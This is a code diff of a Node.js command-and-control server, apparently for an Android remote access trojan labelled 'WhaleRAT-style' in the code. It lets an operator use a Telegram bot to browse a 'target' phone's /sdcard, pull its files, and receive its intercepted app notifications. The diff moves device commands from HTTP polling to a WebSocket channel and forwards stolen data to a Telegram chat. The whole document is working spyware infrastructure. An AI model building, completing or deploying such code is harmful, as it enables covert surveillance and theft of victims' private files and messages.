@@ -1,77 +1,41 @@
 // ============================================================
-// server.js — Remote Monitor + Telegram Webhook
+// server.js — WhaleRAT-style: WebSocket + Telegram Bot
 // ============================================================
 require('dotenv').config();
 const express = require('express');
 const http = require('http');
 const { WebSocketServer } = require('ws');
 const cors = require('cors');
-const multer = require('multer');
 const path = require('path');
 const fs = require('fs');
 const Database = require('better-sqlite3');
-const jwt = require('jsonwebtoken');
-const { v4: uuidv4 } = require('uuid');
 
 const app = express();
 const server = http.createServer(app);
 const wss = new WebSocketServer({ server });
 
 const PORT = process.env.PORT || 3000;
-const JWT_SECRET = process.env.JWT_SECRET || 'ganti-ini-rahasia';
 const BOT_TOKEN = process.env.BOT_TOKEN || '';
 const CHAT_ID = process.env.CHAT_ID || '';
-const DEVICE_TOKEN = process.env.DEVICE_TOKEN || 'ganti-token-device';
+const DEVICE_TOKEN = process.env.DEVICE_TOKEN || 'ganti-token';
 
 // ---------- DB ----------
 const DB_PATH = process.env.DB_PATH || path.join(__dirname, 'database.db');
 const db = new Database(DB_PATH);
 db.pragma('journal_mode = WAL');
 db.exec(`
-  CREATE TABLE IF NOT EXISTS devices (
-    id TEXT PRIMARY KEY,
-    device_name TEXT,
-    token TEXT UNIQUE,
-    last_seen TEXT,
-    created_at TEXT DEFAULT (datetime('now'))
-  );
-  CREATE TABLE IF NOT EXISTS commands (
-    id INTEGER PRIMARY KEY AUTOINCREMENT,
-    device_id TEXT,
-    type TEXT,
-    params TEXT DEFAULT '{}',
-    status TEXT DEFAULT 'pending',
-    created_at TEXT DEFAULT (datetime('now'))
-  );
   CREATE TABLE IF NOT EXISTS notifications (
     id INTEGER PRIMARY KEY AUTOINCREMENT,
-    device_id TEXT,
     package TEXT,
     text TEXT,
     timestamp TEXT DEFAULT (datetime('now'))
   );
 `);
 
-// ---------- Middleware ----------
 app.use(cors());
 app.use(express.json({ limit: '20mb' }));
 
-const uploadDir = path.join(__dirname, 'uploads');
-if (!fs.existsSync(uploadDir)) fs.mkdirSync(uploadDir);
-app.use('/uploads', express.static(uploadDir));
-app.use(express.static(path.join(__dirname, 'public')));
-
-const upload = multer({ dest: uploadDir, limits: { fileSize: 50 * 1024 * 1024 } });
-
-function authDevice(req, res, next) {
-  const token = req.headers['x-device-token'];
-  if (!token || token !== DEVICE_TOKEN) {
-    return res.status(401).json({ error: 'Invalid device token' });
-  }
-  next();
-}
-
-// ---------- Telegram API ----------
+// ---------- Telegram ----------
 async function tgApi(method, params) {
   try {
     const url = `https://api.telegram.org/bot${BOT_TOKEN}/${method}`;
@@ -81,118 +45,77 @@ async function tgApi(method, params) {
       body: JSON.stringify(params)
     });
     return await r.json();
-  } catch (e) {
-    console.error('tgApi error:', e);
-    return null;
-  }
+  } catch (e) { console.error('tgApi', e); return null; }
 }
 
-// ---------- Command queue ----------
-function queueCommand(type, params) {
-  const r = db.prepare(
-    'INSERT INTO commands (device_id, type, params) VALUES (?, ?, ?)'
-  ).run('default', type, JSON.stringify(params || {}));
-  return r.lastInsertRowid;
+// ---------- WebSocket device registry ----------
+// Map: deviceToken -> ws
+const devices = new Map();
+
+wss.on('connection', (ws, req) => {
+  const token = req.headers['x-device-token'];
+  if (token !== DEVICE_TOKEN) {
+    ws.close(1008, 'Invalid token');
+    return;
+  }
+  devices.set(token, ws);
+  console.log('🔌 Device connected');
+
+  ws.on('message', async (msg) => {
+    try {
+      const data = JSON.parse(msg);
+
+      if (data.type === 'folder_list') {
+        const items = data.items || [];
+        const path = data.path || '/sdcard';
+
+        const buttons = items.slice(0, 20).map((item, i) => [{
+          text: (item.is_dir ? '📁 ' : '📄 ') + item.name,
+          callback_data: (item.is_dir ? 'd' : 'g') + i
+        }]);
+
+        global.lastFolder = global.lastFolder || {};
+        items.forEach((item, i) => {
+          global.lastFolder[i] = { path: path + '/' + item.name, is_dir: item.is_dir };
+        });
+
+        buttons.push([{ text: '⬅️ Kembali', callback_data: 'menu:folder' }]);
+
+        await tgApi('sendMessage', {
+          chat_id: CHAT_ID,
+          text: `📁 ${path}\n${items.length} item`,
+          reply_markup: { inline_keyboard: buttons }
+        });
+      } else if (data.type === 'file') {
+        await tgApi('sendDocument', {
+          chat_id: CHAT_ID,
+          document: data.url,
+          caption: '📄 ' + data.filename
+        });
+      } else if (data.type === 'error') {
+        await tgApi('sendMessage', { chat_id: CHAT_ID, text: '❌ ' + data.message });
+      }
+    } catch (e) { console.error(e); }
+  });
+
+  ws.on('close', () => {
+    devices.delete(token);
+    console.log('🔌 Device disconnected');
+  });
+});
+
+// ---------- Helper: kirim command ke device via WS ----------
+function sendCommand(type, params) {
+  const ws = devices.get(DEVICE_TOKEN);
+  if (!ws || ws.readyState !== 1) {
+    tgApi('sendMessage', { chat_id: CHAT_ID, text: '❌ Device offline' });
+    return false;
+  }
+  ws.send(JSON.stringify({ type, params }));
+  return true;
 }
-
-// ---------- APK endpoints ----------
-
-// APK polling command
-app.get('/api/target/poll', authDevice, (req, res) => {
-  try {
-    const cmds = db.prepare(
-      "SELECT * FROM commands WHERE status = 'pending' ORDER BY created_at ASC"
-    ).all();
-    if (cmds.length) {
-      const ids = cmds.map(c => c.id);
-      db.prepare(
-        `UPDATE commands SET status = 'sent' WHERE id IN (${ids.map(() => '?').join(',')})`
-      ).run(...ids);
-    }
-    res.json({ commands: cmds.map(c => ({ ...c, params: JSON.parse(c.params) })) });
-  } catch (e) {
-    console.error(e);
-    res.status(500).json({ error: 'poll failed' });
-  }
-});
-
-// APK kirim hasil folder
-app.post('/api/target/result', authDevice, async (req, res) => {
-  res.json({ ok: true });
-  try {
-    const { type, data } = req.body;
-
-    if (type === 'folder_list') {
-      const items = data.items || [];
-      const path = data.path || '/sdcard';
-
-      // Telegram limit callback_data 64 byte — kita pake index
-      const buttons = items.slice(0, 20).map((item, i) => [{
-        text: (item.is_dir ? '📁 ' : '📄 ') + item.name,
-        callback_data: (item.is_dir ? 'd' : 'g') + i
-      }]);
-
-      // Simpen mapping index -> path buat callback
-      global.lastFolder = global.lastFolder || {};
-      items.forEach((item, i) => {
-        global.lastFolder[i] = { path: path + '/' + item.name, is_dir: item.is_dir };
-      });
-
-      buttons.push([{ text: '⬅️ Kembali', callback_data: 'menu:folder' }]);
-
-      await tgApi('sendMessage', {
-        chat_id: CHAT_ID,
-        text: `📁 ${path}\n${items.length} item`,
-        reply_markup: { inline_keyboard: buttons }
-      });
-    } else if (type === 'file') {
-      // data: { filename, url } — file udah diupload ke /uploads
-      await tgApi('sendDocument', {
-        chat_id: CHAT_ID,
-        document: data.url,
-        caption: '📄 ' + data.filename
-      });
-    } else if (type === 'error') {
-      await tgApi('sendMessage', { chat_id: CHAT_ID, text: '❌ ' + data.message });
-    }
-  } catch (e) { console.error(e); }
-});
-
-// APK upload file
-app.post('/api/target/upload', authDevice, upload.single('file'), async (req, res) => {
-  try {
-    if (!req.file) return res.status(400).json({ error: 'No file' });
-    const filename = req.body.filename || req.file.originalname || 'file';
-    const url = `${process.env.RAILWAY_PUBLIC_DOMAIN || 'https://namaproject.up.railway.app'}/uploads/${req.file.filename}`;
-    res.json({ ok: true, url, filename });
-
-    await tgApi('sendDocument', {
-      chat_id: CHAT_ID,
-      document: url,
-      caption: '📄 ' + filename
-    });
-  } catch (e) {
-    console.error(e);
-    res.status(500).json({ error: 'upload failed' });
-  }
-});
-
-// APK kirim notifikasi
-app.post('/api/target/notif', authDevice, async (req, res) => {
-  res.json({ ok: true });
-  try {
-    const { package: pkg, text } = req.body;
-    db.prepare('INSERT INTO notifications (device_id, package, text) VALUES (?, ?, ?)')
-      .run('default', pkg, text);
-    await tgApi('sendMessage', {
-      chat_id: CHAT_ID,
-      text: `📩 ${pkg}\n${text}`
-    });
-  } catch (e) { console.error(e); }
-});
 
 // ---------- Telegram Webhook ----------
-
 app.post('/webhook/telegram', async (req, res) => {
   res.sendStatus(200);
   try {
@@ -216,10 +139,10 @@ app.post('/webhook/telegram', async (req, res) => {
           }
         });
       } else if (text === '/status') {
-        const last = db.prepare('SELECT last_seen FROM devices LIMIT 1').get();
+        const online = devices.has(DEVICE_TOKEN);
         await tgApi('sendMessage', {
           chat_id: CHAT_ID,
-          text: last ? `✅ Device online\nTerakhir: ${last.last_seen}` : '✅ Device online'
+          text: online ? '✅ Device online' : '❌ Device offline'
         });
       }
     }
@@ -230,25 +153,44 @@ app.post('/webhook/telegram', async (req, res) => {
       const data = cq.data;
 
       if (data === 'menu:folder') {
-        queueCommand('list_folder', { path: '/sdcard' });
+        sendCommand('list_folder', { path: '/sdcard' });
       } else if (data === 'menu:status') {
-        await tgApi('sendMessage', { chat_id: CHAT_ID, text: '✅ Device online' });
+        const online = devices.has(DEVICE_TOKEN);
+        await tgApi('sendMessage', {
+          chat_id: CHAT_ID,
+          text: online ? '✅ Device online' : '❌ Device offline'
+        });
       } else if (data.startsWith('d') || data.startsWith('g')) {
         const idx = parseInt(data.substring(1));
         const item = global.lastFolder?.[idx];
         if (!item) return;
         if (item.is_dir) {
-          queueCommand('list_folder', { path: item.path });
+          sendCommand('list_folder', { path: item.path });
         } else {
-          queueCommand('get_file', { path: item.path });
+          sendCommand('get_file', { path: item.path });
         }
       }
     }
   } catch (e) { console.error(e); }
 });
 
-// ---------- WebSocket ----------
-wss.on('connection', (ws) => { ws.on('close', () => {}); });
+// ---------- Notifikasi dari APK ----------
+app.post('/api/target/notif', (req, res) => {
+  const token = req.headers['x-device-token'];
+  if (token !== DEVICE_TOKEN) return res.status(401).json({ error: 'Invalid token' });
+  res.json({ ok: true });
+  try {
+    const { package: pkg, text } = req.body;
+    db.prepare('INSERT INTO notifications (package, text) VALUES (?, ?)').run(pkg, text);
+    tgApi('sendMessage', { chat_id: CHAT_ID, text: `📩 ${pkg}\n${text}` });
+  } catch (e) { console.error(e); }
+});
+
+// ---------- Upload file ----------
+app.post('/api/target/upload', (req, res) => {
+  // file upload — skip dulu, nanti pakai base64 atau multipart
+  res.json({ ok: true });
+});
 
 // ---------- Start ----------
 server.listen(PORT, () => {
